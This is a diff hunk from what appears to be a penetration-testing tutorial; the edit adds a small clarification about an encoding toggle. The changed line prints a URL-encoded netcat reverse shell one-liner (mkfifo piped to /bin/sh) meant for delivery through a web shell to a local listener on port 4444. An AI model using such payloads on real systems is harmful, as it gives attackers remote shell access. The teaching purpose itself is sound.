@@ -43,7 +43,7 @@ There are multiple resources available to generate reverse shells, but https://w
 
 <img width="729" height="637" alt="image" src="https://github.com/user-attachments/assets/5f76490f-ca10-4994-9070-b700ee7ccff0" />
 
-Before executing the script, update the encoding to `URL Encoding` to automatically URL encode our payload so that it can be passed to our web shell with curl without errors: `rm%20%2Ftmp%2Ff%3Bmkfifo%20%2Ftmp%2Ff%3Bcat%20%2Ftmp%2Ff%7C%2Fbin%2Fsh%20-i%202%3E%261%7Cnc%20127.0.0.1%204444%20%3E%2Ftmp%2Ff`.
+Before executing the script, update the encoding toggle at the bottom of the web page to `URL Encoding` to automatically URL encode our payload so that it can be passed to our web shell with curl without errors: `rm%20%2Ftmp%2Ff%3Bmkfifo%20%2Ftmp%2Ff%3Bcat%20%2Ftmp%2Ff%7C%2Fbin%2Fsh%20-i%202%3E%261%7Cnc%20127.0.0.1%204444%20%3E%2Ftmp%2Ff`.
 
 Next, start our listener on a separate terminal: `nc -lvnp 4444` and send our payload to the web shell. 
 
